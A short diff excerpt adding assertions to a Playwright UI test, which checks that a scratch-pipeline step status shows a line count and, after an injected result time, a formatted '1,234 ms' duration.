+    const status = page.locator('#scratch-root .sp-step').nth(0).locator('.sp-step-status');
+    await expect(status).toContainText('3 lines');
+    await expect(status).not.toContainText(/\d ms/);
+    await page.evaluate(() => {
+      const app = (window as any).app, s = app._scratchCurrent;
+      s.results[0] = Object.assign({}, s.results[0], { ms: 1234 });
+      app._scratchPaintResult(s, 0);
+    });
+    await expect(status).toContainText('1,234 ms');
   });
 
   test('paste, add steps, see each output and the indicators beside it', async ({ page }) => {
